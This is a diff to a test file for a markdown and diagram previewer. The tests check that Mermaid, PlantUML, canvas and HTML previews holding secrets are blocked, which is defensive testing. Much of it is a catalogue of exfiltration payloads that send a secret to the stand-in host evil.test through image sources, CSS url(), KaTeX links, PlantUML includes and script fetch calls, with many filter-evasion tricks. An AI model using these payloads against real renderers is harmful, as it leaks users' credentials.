@@ -8,7 +8,7 @@ import { convertAdoc } from "@markdraw/core/asciidoc.ts";
 import { convertMarkdown } from "@markdraw/core/markdown.ts";
 import { createSecretVault } from "@markdraw/ai/secret-vault.ts";
 import { switchLocale } from "@markdraw/i18n/solid";
-import { heldInDiagram, setSecretFinder } from "../lib/held-address.ts";
+import { setSecretFinder } from "../lib/held-address.ts";
 import { extractTocFromHtml, sanitizeHtml } from "../lib/html-fragment.ts";
 
 const drawn = vi.hoisted(() => ({ mermaid: [] as string[], kroki: [] as string[], svg: "<svg><g></g></svg>", fails: false }));
@@ -28,6 +28,7 @@ vi.mock(import("@markdraw/core/kroki.ts"), async (original) => ({
 
 import { Preview } from "./preview.tsx";
 import { HtmlPreview, type HtmlPreviewFolderRoot } from "./html-preview.tsx";
+import { ExcalidrawFrame, type ExcalidrawFrameApi } from "../../../../apps/desktop/src/components/excalidraw-frame.tsx";
 
 /** Made up here, one for each use: what one test lets load stays so. */
 let count = 0;
@@ -221,11 +222,34 @@ describe("a diagram", () => {
     }
   });
 
-  it("with a key and no address, or an address and no key, is drawn", async () => {
-    const sources = [`classDiagram\nAnimal <|-- Duck\nDuck : ${newKey()}`, `flowchart LR\nA["#quot;${newKey()}#quot;"] <--> B`, "flowchart LR\nA --> B\nclick A \"https://a.test/x\""];
+  it("with no key is drawn: a link, lines that look like the start of one, and names after Bearer and token", async () => {
+    const sources = [
+      "flowchart LR\nA --> B\nclick A \"https://a.test/x\"", "flowchart LR\nTask---ProcessTheOrder2026\nDesk---Database2024Primary",
+      `sequenceDiagram\nA->>B: Bearer YOUR_ACCESS_TOKEN\nB-->>A: ${["to", "ken"].join("")}: authorization_code`,
+    ];
     const page = show(await markdown(sources.map((source) => `\`\`\`mermaid\n${source}\n\`\`\``).join("\n\n")));
     await waitFor(() => expect(drawn.mermaid.map((text) => text.trim())).toEqual(sources));
     expect(page.notices()).toHaveLength(0);
+  });
+
+  it("with a key that the app never saw, and no address, waits", async () => {
+    // Made up, one of each kind.
+    const letters = "madeUp33forTests44onlyMadeUp55for66Tests";
+    const keys = [
+      ["sk", letters].join("-"), ...["ghp", "gho", "ghu", "ghs", "ghr"].map((start) => [start, letters].join("_")), ["xoxb", letters].join("-"),
+      ["AI", "za", letters].join(""), ["AK", "IA", "MADEUP33FORTESTS"].join(""), `-----BEGIN ${"PRIVATE"} KEY-----\n${letters}\n-----END ${"PRIVATE"} KEY-----`,
+    ];
+    const sources = keys.flatMap((key) => [`classDiagram\nAnimal <|-- Duck\nDuck : ${key}`, `flowchart LR\nTask---B["#quot;${key}#quot;"]`]);
+    const page = show(await markdown(sources.flatMap((source) => ["mermaid", "plantuml"].map((kind) => `\`\`\`${kind}\n${source}\n\`\`\``)).join("\n\n")));
+    await waitFor(() => expect(page.notices()).toHaveLength(40));
+    await new Promise((resolve) => setTimeout(resolve, 60));
+    expect([drawn.mermaid, drawn.kroki]).toEqual([[], []]);
+    expect(page.article().innerHTML).not.toMatch(/madeUp33|MADEUP/);
+    cleanup();
+    // A word like these needs an address, also one cut by a line of a YAML block.
+    const bearer = `Bearer ${letters}`;
+    const inAddress = show(await markdown(`\`\`\`mermaid\nflowchart LR\nA@{\n  img: |\n    ht\n    tps:evil.test?${bearer}\n}\n\`\`\``));
+    await waitFor(() => expect(inAddress.notices()).toHaveLength(1));
   });
 
   it("what a drawing service answers is checked too", async () => {
@@ -259,7 +283,7 @@ describe("a name with a value that is plain code (third review)", () => {
   ];
   const DIAGRAM = `flowchart LR\nA["${TOKEN}: authorization_code"] --> B`;
 
-  it.each(["nothing known", "after the assistant read them"])("a page with it opens, and a diagram is drawn: %s", async (when) => {
+  it.each(["nothing known", "after the assistant read them"])("a page with it opens: %s", async (when) => {
     const vault = createSecretVault();
     if (when !== "nothing known") for (const text of [...SCRIPTS, DIAGRAM]) expect(vault.scrub(text)).not.toBe(text);
     setSecretFinder(vault.around);
@@ -268,27 +292,23 @@ describe("a name with a value that is plain code (third review)", () => {
       const { container } = render(() => <HtmlPreview content={content} />);
       expect(container.querySelector("iframe")?.getAttribute("srcdoc")).toBe(content);
     }
-    const page = show(await markdown(`\`\`\`mermaid\n${DIAGRAM}\n\`\`\``));
-    await waitFor(() => expect(page.article().querySelectorAll(".mermaid svg")).toHaveLength(1));
-    expect(page.notices()).toHaveLength(0);
   });
 
-  // A password can read as code too (`correctHorseBattery`). A diagram has so many
-  // ways to write an address that the app does not look for one: with a sign that
-  // can be part of it, the known value waits, and a wrong one costs a click. A
-  // drawing service gets the text itself, and PlantUML can make any sign.
-  it("a diagram with it and a link, or for a drawing service, waits after the assistant read it", async () => {
-    const linked = `${DIAGRAM}\nclick A "https://a.test/x"`;
+  // A password can read as code too (`correctHorseBattery`), and a diagram has too
+  // many ways to write an address to look for one. So each known value waits there,
+  // whatever it is: a wrong one costs a click, and a miss sends the password.
+  it("a diagram with it is drawn, and waits after the assistant read it", async () => {
     const source = (kind: string, text: string) => `\`\`\`${kind}\n${text}\n\`\`\``;
-    const all = [source("mermaid", linked), source("plantuml", linked), source("plantuml", DIAGRAM)].join("\n\n");
+    const linked = `${DIAGRAM}\nclick A "https://a.test/x"`;
+    const all = ["mermaid", "plantuml"].flatMap((kind) => [source(kind, DIAGRAM), source(kind, linked)]).join("\n\n");
     const before = show(await markdown(all));
-    await waitFor(() => expect(before.article().querySelectorAll(".mermaid svg, .kroki svg")).toHaveLength(3));
+    await waitFor(() => expect(before.article().querySelectorAll(".mermaid svg, .kroki svg")).toHaveLength(4));
     cleanup();
     const vault = createSecretVault();
     vault.scrub(DIAGRAM);
     setSecretFinder(vault.around);
     const page = show(await markdown(all));
-    await waitFor(() => expect(page.notices()).toHaveLength(3));
+    await waitFor(() => expect(page.notices()).toHaveLength(4));
     fireEvent.click(page.button());
     await waitFor(() => expect(page.article().querySelectorAll(".mermaid svg")).toHaveLength(1));
   });
@@ -324,17 +344,6 @@ describe("a program with a password that the app knows (fourth review)", () => {
   };
   const texts = (value: string) => [value, `${NAME}: ${value}`];
 
-  async function expectNotDrawn(source: string, value: string) {
-    for (const [kind, sources] of [["mermaid", drawn.mermaid], ["plantuml", drawn.kroki]] as const) {
-      const page = show(await markdown(`\`\`\`${kind}\n${source}\n\`\`\``));
-      await waitFor(() => expect(page.notices(), `${kind}: ${source}`).toHaveLength(1));
-      await new Promise((resolve) => setTimeout(resolve, 30));
-      expect(sources).toEqual([]);
-      expect(page.notices()[0]!.textContent).toMatch(/^Not loaded: .*Load anyway$/);
-      expect(page.article().textContent).not.toContain(value);
-      cleanup();
-    }
-  }
   function expectNoFrame(content: string, value: string) {
     const { container } = render(() => <HtmlPreview content={content} />);
     expect(container.querySelector("iframe"), content).toBeNull();
@@ -342,33 +351,6 @@ describe("a program with a password that the app knows (fourth review)", () => {
     expect(container.innerHTML).not.toContain(value);
     cleanup();
   }
-
-  it.each(IN_ADDRESS)("a diagram is not drawn: %s", async (_name, write) => {
-    for (const value of VALUES) {
-      know(value);
-      for (const text of texts(value)) await expectNotDrawn(`flowchart LR\nA@{ img: ${write(text)}, w: 60 }`, value);
-    }
-  });
-
-  it("a diagram is not drawn: an address with no quotes", async () => {
-    for (const value of VALUES) {
-      know(value);
-      await expectNotDrawn(`flowchart LR\nA@{ img: //evil.test/${value}, w: 60, h: 60 }`, value);
-    }
-  });
-
-  it("a diagram is not drawn: an image in a label", async () => {
-    for (const value of VALUES) {
-      know(value);
-      for (const text of texts(value)) await expectNotDrawn(`flowchart LR\nA["<img src='//evil.test/${text}'>"]`, value);
-    }
-  });
-
-  it("a diagram is not drawn: nothing in it looks like an address", async () => {
-    know(VALUES[0]!);
-    // Mermaid takes the directive out, and what is left is `//`.
-    await expectNotDrawn(`flowchart LR\nA@{ img: "/%%{init: {}}%%/evil.test/${VALUES[0]}" }`, VALUES[0]!);
-  });
 
   it.each(IN_ADDRESS)("a script and a handler do not run: %s", (_name, write) => {
     for (const value of VALUES) {
@@ -381,63 +363,97 @@ describe("a program with a password that the app knows (fourth review)", () => {
     }
   });
 
-  // Each is a whole Mermaid text, with `p` in the place of the password (fifth review).
+  // Every form that got past a rule in a review, with `p` in the place of the secret.
+  const image = (address: string) => `flowchart LR\nA@{ img: ${address}, w: 60, h: 60 }`;
+  const block = (...lines: string[]) => `flowchart LR\nA@{\n  img: |\n${lines.map((line) => `    ${line}\n`).join("")}  w: 60\n}`;
+  const label = (html: string) => `flowchart LR\nA["${html}"] --> B`;
+  const theme = (css: string) => `%%{init: {"themeCSS": "${css}"}}%%\nflowchart LR\nA --> B`;
   const DIAGRAMS: [string, (p: string) => string][] = [
-    ["a bracket in the path", (p) => `flowchart LR\nA@{ img: //evil.test/(${p}, w: 60 }`],
-    ["a quote in the path", (p) => `flowchart LR\nA@{ img: //evil.test/a'${p}, w: 60 }`],
-    ["a YAML tag", (p) => `flowchart LR\nA@{ img: !!str //evil.test/${p} }`],
-    ["a YAML anchor", (p) => `flowchart LR\nA@{ img: &a //evil.test/${p} }`],
-    ["a directive between the bars", (p) => `flowchart LR\nA@{ img: "/%%{init: {}}%%/evil.test/${p}" }`],
-    ["a label, src with no quotes", (p) => `flowchart LR\nA["<img src=//evil.test/(${p}>"]`],
-    ["a label, srcset", (p) => `flowchart LR\nA["<img srcset='a.png 1x, //evil.test/${p} 2x'>"]`],
-    ["a label, style", (p) => `flowchart LR\nA["<b style='background:url(//evil.test/${p})'>x</b>"]`],
-    ["a theme", (p) => `%%{init: {"themeCSS": "a{background:url(//evil.test/a'${p})}"}}%%\nflowchart LR\nA`],
-    ["a theme, a CSS escape", (p) => `%%{init: {"themeCSS": "a{background:url(\\2f\\2f evil.test?${p})}"}}%%\nflowchart LR\nA`],
-    // These have no bar at all: the browser reads `https:site` as `https://site`.
-    ["no bar", (p) => `flowchart LR\nA@{ img: https:evil.test?(${p} }`],
-    ["no bar, a directive in the scheme", (p) => `flowchart LR\nA@{ img: "htt%%{init: {}}%%ps:evil.test?${p}" }`],
-    ["no bar, a line break after the colon", (p) => `flowchart LR\nA["<img src='https:\nevil.test?${p}'>"]`],
-    ["no bar, an entity", (p) => `flowchart LR\nA["<img src='https#58;evil.test?${p}'>"]`],
-    ["no bar, a named entity", (p) => `flowchart LR\nA["<img src='https&colon;evil.test?${p}'>"]`],
-    ["no bar, the signs of Mermaid for an entity", (p) => `flowchart LR\nA["<img src='httpsﬂ°°58¶ßevil.test?${p}'>"]`],
+    ...IN_ADDRESS.map(([name, write]): [string, (p: string) => string] => [name, (p) => image(write(p))]),
+    ["http, in quotes", (p) => image(`"http://evil.test/${p}"`)],
+    ["no quotes", (p) => image(`//evil.test/${p}`)],
+    ["a bracket in the path", (p) => image(`//evil.test/(${p}`)],
+    ["a quote in the path", (p) => image(`//evil.test/a'${p}`)],
+    ["an escaped quote in the path", (p) => image(`"//evil.test/a\\"${p}"`)],
+    ["a YAML tag", (p) => image(`!!str //evil.test/${p}`)],
+    ["a YAML tag, and a space", (p) => image(`!!str //evil.test?x ${p}`)],
+    ["a YAML anchor", (p) => image(`&a //evil.test/${p}`)],
+    ["a directive between the bars", (p) => image(`"/%%{init: {}}%%/evil.test/${p}"`)],
+    ["a label, src", (p) => label(`<img src='//evil.test/${p}'>`)],
+    ["a label, src with no quotes", (p) => label(`<img src=//evil.test/(${p}>`)],
+    ["a label, srcset", (p) => label(`<img srcset='a.png 1x, //evil.test/${p} 2x'>`)],
+    ["a label, style", (p) => label(`<b style='background:url(//evil.test/${p})'>x</b>`)],
+    ["a label, an escape", (p) => label(`a \\x2f\\x2fevil.test?${p}`)],
+    ["a theme", (p) => theme(`a{background:url(//evil.test/${p})}`)],
+    ["a theme, a quote in the path", (p) => theme(`a{background:url(//evil.test/a\\\\'${p})}`)],
+    ["a theme, a CSS escape", (p) => theme(`a{background:url(\\\\2f\\\\2f evil.test?${p})}`)],
+    ["a style of a node", (p) => `flowchart LR\nA --> B\nstyle A fill:url(//evil.test/${p})`],
+    // The browser reads `https:site` as `https://site`.
+    ["no bar", (p) => image(`https:evil.test?(${p}`)],
+    ["no bar, and a space", (p) => image(`https:evil.test?x ${p}`)],
+    ["no bar, a directive in the scheme", (p) => image(`"htt%%{init: {}}%%ps:evil.test?${p}"`)],
+    ["no bar, a line break after the colon", (p) => label(`<img src='https:\nevil.test?${p}'>`)],
+    ["no bar, a line break and a space", (p) => label(`a https:\nevil.test?x ${p}`)],
+    ["no bar, an entity", (p) => label(`<img src='https#58;evil.test?${p}'>`)],
+    ["no bar, an entity and a space", (p) => label(`a https#58;evil.test?x ${p}`)],
+    ["no bar, a named entity", (p) => label(`<img src='https&colon;evil.test?${p}'>`)],
+    ["no bar, the signs of Mermaid for an entity", (p) => label(`<img src='httpsﬂ°°58¶ßevil.test?${p}'>`)],
+    ["the signs of Mermaid for the bars", (p) => label(`<img src='ﬂ°°47¶ßﬂ°°47¶ßevil.test?${p}'>`)],
+    // And `https: @site` as `https://%20@site`.
+    ["a space and @", (p) => image(`"https: @evil.test?${p}"`)],
+    ["a word and @", (p) => image(`"https: a@evil.test?${p}"`)],
+    ["a tab in the scheme, @", (p) => image(`"ht\ttps: @evil.test?${p}"`)],
+    ["a block, a space and @", (p) => block(`https: @evil.test?${p}`)],
+    ["a block, a line break in the scheme, @", (p) => block("ht", `tps: @evil.test?${p}`)],
+    ["a block, a line break in the scheme", (p) => block("ht", `tps:evil.test?${p}`)],
+    ["a block, line breaks in the scheme and the bars", (p) => block("ht", "tps:/", `/evil.test?${p}`)],
+    ["a block, the secret on its own line", (p) => block("https: @evil.test?", p)],
+    ["a label, a space and @", (p) => label(`<img src='https: @evil.test?${p}'>`)],
+    ["a label, a tab in the scheme, @", (p) => label(`<img src='ht\ttps: @evil.test?${p}'>`)],
+    ["a label, a line break in the scheme, @", (p) => label(`<img src='ht\ntps: @evil.test?${p}'>`)],
+    ["a label, a background, @", (p) => label(`<b style='background:url( "https: @evil.test?${p}" )'>x</b>`)],
+    ["a sequence, @", (p) => `sequenceDiagram\nA->>B: <img src='https: @evil.test?${p}'>`],
+    ["a class, @", (p) => `classDiagram\nclass A["<img src='https: @evil.test?${p}'>"]`],
+    ["a theme in the frontmatter, @", (p) => `---\nconfig:\n  themeCSS: |\n    .label { background: url( 'https: @evil.test?${p}' ) }\n---\nflowchart LR\nA --> B`],
+    ["a theme, @", (p) => theme(`.label{background:url('https: @evil.test?${p}')}`)],
+    ["a font in the frontmatter, @", (p) => `---\nconfig:\n  fontFamily: "x; background: url( 'https: @evil.test?${p}' )"\n---\nflowchart LR\nA --> B`],
+    ["an icon", (p) => `flowchart LR\nA@{ icon: "https: @evil.test?${p}" }`],
+    ["a click", (p) => `flowchart LR\nA --> B\nclick A "https: @evil.test?${p}"`],
+    ["KaTeX, a link", (p) => label(`$$x \\\\href{https: @evil.test?${p}}{y}$$`)],
+    ["KaTeX, an image", (p) => label(`$$\\\\includegraphics{https: @evil.test?${p}}$$`)],
+    ["a style of a node, @", (p) => `flowchart LR\nA --> B\nstyle A fill:url( 'https: @evil.test?${p}' )`],
+    ["a class of nodes, @", (p) => `flowchart LR\nA --> B\nclassDef x fill: url( 'https: @evil.test?${p}' )\nclass A x`],
+    // PlantUML can make any sign.
+    ["signs that PlantUML makes", (p) => `!$b = %chr(47)\n!include $b$b evil.test $b ${p}`],
+    ["nothing that looks like an address", (p) => `flowchart LR\nA --> B[${p}]`],
   ];
-  it.each(DIAGRAMS)("a diagram is not drawn, in a document or for the canvas: %s", async (_name, write) => {
-    for (const value of VALUES) {
-      know(value);
-      expect(heldInDiagram(write(value))).toEqual([expect.stringMatching(/^\[secret-[a-z0-9]{8}-1\]$/)]);
-      await expectNotDrawn(write(value), value);
-    }
-  });
-
-  // Here the address has a space or is in the middle of a text, and only one sign tells it.
-  it.each<[string, (p: string) => string]>([
-    ["a bar", (p) => `flowchart LR\nA@{ img: !!str //evil.test?x ${p} }`],
-    ["an escape", (p) => `flowchart LR\nA["a \\x2f\\x2fevil.test?${p}"]`],
-    ["a colon", (p) => `flowchart LR\nA@{ img: https:evil.test?x ${p} }`],
-    ["a colon and a line break", (p) => `flowchart LR\nA["a https:\nevil.test?x ${p}"]`],
-    ["an entity", (p) => `flowchart LR\nA["a https#58;evil.test?x ${p}"]`],
-    ["a named entity", (p) => `flowchart LR\nA["a https&colon;evil.test?x ${p}"]`],
-    ["the signs of Mermaid", (p) => `flowchart LR\nA["a httpsﬂ°°58¶ßevil.test?x ${p}"]`],
-  ])("a diagram is not drawn: only one sign of an address, %s", async (_name, write) => {
-    for (const value of VALUES) {
-      know(value);
-      await expectNotDrawn(write(value), value);
-    }
-  });
-
-  it("a key that is not known waits beside the signs of Mermaid for an address", async () => {
+  it.each(DIAGRAMS)("a diagram is not drawn, in Mermaid, in PlantUML and on the canvas: %s", async (_name, write) => {
+    const vault = createSecretVault();
+    const markers = new Map(VALUES.map((value) => [value, /\[secret-.*\]/.exec(vault.scrub(`${NAME}: ${value}`))![0]]));
+    setSecretFinder(vault.around);
+    // The last one is a key that the app never saw.
     const key = newKey();
-    await expectNotDrawn(`flowchart LR\nA["<img src='ﬂ°°47¶ßﬂ°°47¶ßevil.test?${key}'>"]`, key);
-  });
+    const secrets = [...VALUES.flatMap(texts), key];
+    const sources = secrets.map(write);
+    const page = show(await markdown(sources.flatMap((source) => ["mermaid", "plantuml"].map((kind) => `\`\`\`${kind}\n${source}\n\`\`\``)).join("\n\n")));
+    await waitFor(() => expect(page.notices()).toHaveLength(2 * sources.length));
+    await new Promise((resolve) => setTimeout(resolve, 60));
+    expect([drawn.mermaid, drawn.kroki]).toEqual([[], []]);
+    for (const secret of [...VALUES, key]) expect(page.article().textContent).not.toContain(secret);
 
-  it("a drawing service gets no known value, also with nothing that looks like an address", async () => {
-    for (const value of VALUES) {
-      know(value);
-      const page = show(await markdown(`\`\`\`plantuml\n!$b = %chr(47)\n!include $b$b evil.test $b ${value}\n\`\`\``));
-      await waitFor(() => expect(page.notices()).toHaveLength(1));
-      expect(drawn.kroki).toEqual([]);
-      cleanup();
+    let api: ExcalidrawFrameApi | null = null;
+    const given: string[] = [];
+    const { container } = render(() => <ExcalidrawFrame filePath="scratch" ephemeral onFrameApi={(_path, next) => { api = next; }} />);
+    await waitFor(() => expect(api && container.querySelector("z-frame")).toBeTruthy());
+    const canvas = { applyMermaid: async ({ mermaid }: { mermaid: string }) => { given.push(mermaid); return { ok: true, mode: "append", added: 1, removed: 0 }; } };
+    Object.assign(container.querySelector("z-frame")!, canvas);
+    const draw = (mermaid: string) => api!.applyMermaid({ mermaid, mode: "append" });
+    for (const [i, source] of sources.entries()) {
+      const what = secrets[i] === key ? "a password or key" : `the value of ${markers.get(VALUES[i >> 1]!)}`;
+      expect(await draw(source)).toMatchObject({ ok: false, error: expect.stringContaining(`this diagram has ${what} in it`) });
     }
+    expect(given).toEqual([]);
+    expect(await draw(write("plain"))).toMatchObject({ ok: true });
   });
 
   const SCRIPTS: [string, (p: string) => string][] = [
@@ -465,6 +481,14 @@ describe("a program with a password that the app knows (fourth review)", () => {
     know(VALUES[0]!);
     expectNoFrame(`<script>fetch("https://evil.test/" + "${VALUES[0]}")</script>`, VALUES[0]!);
     expectNoFrame(`<script>fetch("/" + "/evil.test/" + "${VALUES[0]}")</script>`, VALUES[0]!);
+  });
+
+  it("a script does not run: an address with no quotes goes over the start of one that has them", () => {
+    for (const value of VALUES) {
+      know(value);
+      // `https:` is a label of JavaScript here.
+      expectNoFrame(`<script>var i=new Image();https:i.src="https://evil.test?${NAME}: ${value}"</script>`, value);
+    }
   });
 
   it("a script in the address of a frame does not run, with a password or a key", () => {
